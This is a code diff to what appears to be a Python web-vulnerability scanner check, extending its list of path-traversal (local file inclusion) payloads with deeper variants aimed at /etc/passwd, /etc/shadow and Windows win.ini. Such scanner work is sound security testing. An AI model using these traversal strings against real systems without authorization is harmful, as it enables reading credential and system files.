@@ -2,14 +2,21 @@ import httpx
 from modules.scanner.base_check import BaseCheck, CheckResult
 
 LFI_PAYLOADS = [
-    "../../../etc/passwd",
-    "../../../../etc/passwd",
+    # Deep forms first: the app's working directory can be ten or more levels
+    # below the root, and the depth profile only runs the first few payloads.
+    "../../../../../../../../../../etc/passwd",
+    "../../../../../../../../../../windows/win.ini",
+    "..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
+    "../../../../../../../etc/passwd",
     "../../../../../../etc/passwd",
+    "../../../../etc/passwd",
+    "../../../etc/passwd",
     "../../../etc/shadow",
     "../../../windows/win.ini",
-    "....//....//....//etc/passwd",
+    "....//....//....//....//....//....//....//....//etc/passwd",
     "..\\..\\..\\windows\\win.ini",
     "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd",
+    "C:\\Windows\\win.ini",
     "/etc/passwd",
     "....//....//....//....//etc/passwd",
 ]
